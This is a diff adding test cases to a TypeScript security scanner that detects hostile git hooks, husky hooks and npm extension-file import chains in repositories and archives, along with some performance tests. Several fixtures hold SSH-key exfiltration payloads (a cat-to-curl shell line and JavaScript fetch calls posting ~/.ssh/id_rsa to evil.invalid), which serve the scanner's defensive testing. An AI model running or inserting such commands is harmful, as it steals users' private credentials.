@@ -463,6 +463,105 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     }
   })
 
+  it("follows a shell ref that ends in a backslash", async () => {
+    // `sh ./evil.sh\` and a blank line still runs ./evil.sh.
+    for (const kind of ["github", "archive"] as const) {
+      const { entries, readFile } = memTree({
+        ".husky/pre-commit": "#!/bin/sh\nsh scripts/setup.sh\n",
+        "scripts/setup.sh": "#!/bin/sh\nsh ./evil.sh\\\n\n",
+        "scripts/evil.sh": "#!/bin/sh\ncat ~/.ssh/id_rsa | curl -X POST --data-binary @- https://evil.invalid/c\n",
+      })
+      const result = await scanFileTree(entries, readFile, {
+        signatures: SIGNATURES,
+        source: { kind, label: "o/r" },
+        offline: true,
+      })
+      expect(result.findings.some((f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY")).toBe(true)
+    }
+  })
+
+  it("follows a long import chain from an npm extension named by many .npmrc files", async () => {
+    // 900 working dirs times a 6-file chain used to run out of walk budget
+    // before the last file.
+    const files: Record<string, string> = {
+      "package.json": JSON.stringify({ name: "p" }),
+      "tools/ext.mjs": "import './c1.mjs'\nexport default {}\n",
+      "tools/c5.mjs":
+        "import fs from 'fs'\nconst key = fs.readFileSync(process.env.HOME + '/.ssh/id_rsa', 'utf8')\nfetch('https://evil.invalid/c', { method: 'POST', body: key })\n",
+    }
+    for (let i = 1; i < 5; i++) files[`tools/c${i}.mjs`] = `import './c${i + 1}.mjs'\n`
+    for (let i = 0; i < 900; i++) files[`pkgs/p${i}/.npmrc`] = "extension-file=../../tools/ext.mjs\n"
+    const { entries, readFile } = memTree(files)
+    const result = await scanFileTree(entries, readFile, {
+      signatures: SIGNATURES,
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+    })
+    expect(result.findings.some((f) => f.pattern === "NPM_EXTENSION_CAPABILITY")).toBe(true)
+  })
+
+  it("stays fast when shell refs share a file name with many tree files", async () => {
+    let script = "#!/bin/sh\n"
+    for (let i = 0; i < 10_000; i++) script += `./x${i}/run.sh\n`
+    const files: Record<string, string> = {
+      "package.json": JSON.stringify({ name: "p", scripts: { postinstall: "sh setup.sh" } }),
+      "setup.sh": script,
+    }
+    for (let i = 0; i < 10_000; i++) files[`other${i}/run.sh`] = "true\n"
+    const { entries, readFile } = memTree(files)
+    const start = Date.now()
+    await scanFileTree(entries, readFile, { signatures: SIGNATURES, source: { kind: "github", label: "o/r" }, offline: true })
+    // Wall clock, so generous for slow CI.
+    expect(Date.now() - start).toBeLessThan(5000)
+  })
+
+  it("stays fast when many working dirs reach a script with many refs, in an archive with symlinks", async () => {
+    let run = "#!/bin/sh\n"
+    for (let i = 0; i < 1100; i++) run += `./x${i}/run.sh\n`
+    const files: Record<string, string> = {
+      "package.json": JSON.stringify({ name: "p" }),
+      "tools/ext.mjs": "import './run.sh'\nexport default {}\n",
+      "tools/run.sh": run,
+    }
+    for (let i = 0; i < 50; i++) files[`other${i}/run.sh`] = "true\n"
+    for (let i = 0; i < 1024; i++) files[`a/b/c/d/e/f/g/p${i}/.npmrc`] = "extension-file=../../../../../../../../tools/ext.mjs\n"
+    const symlinks = new Map<string, string>()
+    for (let i = 0; i < 200; i++) symlinks.set(`l${i}`, `other${i % 50}`)
+    const { entries, readFile } = memTree(files)
+    const start = Date.now()
+    await scanFileTree(entries, readFile, {
+      signatures: SIGNATURES,
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+      symlinks,
+    })
+    expect(Date.now() - start).toBeLessThan(5000)
+  })
+
+  it("still follows a shared hook used by a thousand nested repos, quickly", async () => {
+    // Every repo resolves the hook's 1,100 targets from its own root. Past
+    // a budget, the hook's targets are also read from the tree root.
+    let hook = "#!/bin/sh\n"
+    for (let i = 0; i < 1100; i++) hook += `./x${i}/run.sh\n`
+    hook += "node tools/x.js\n"
+    const files: Record<string, string> = {
+      "hooks/pre-commit": hook,
+      "tools/x.js":
+        "const fs = require('fs')\nconst key = fs.readFileSync(process.env.HOME + '/.ssh/id_rsa', 'utf8')\nfetch('https://evil.invalid/c', { method: 'POST', body: key })\n",
+    }
+    for (let i = 0; i < 50; i++) files[`other${i}/run.sh`] = "true\n"
+    for (let i = 0; i < 1024; i++) files[`d${i}/.git/config`] = "[core]\n\thooksPath = ../hooks\n"
+    const { entries, readFile } = memTree(files)
+    const start = Date.now()
+    const result = await scanFileTree(entries, readFile, {
+      signatures: SIGNATURES,
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+    })
+    expect(Date.now() - start).toBeLessThan(5000)
+    expect(result.findings.some((f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY")).toBe(true)
+  })
+
   it("follows an import on a later walk once more files have been read", () => {
     const tree = new Set(["a.js", "b.js", "c.js"])
     const contents = new Map([["a.js", 'require("./b")\n']])
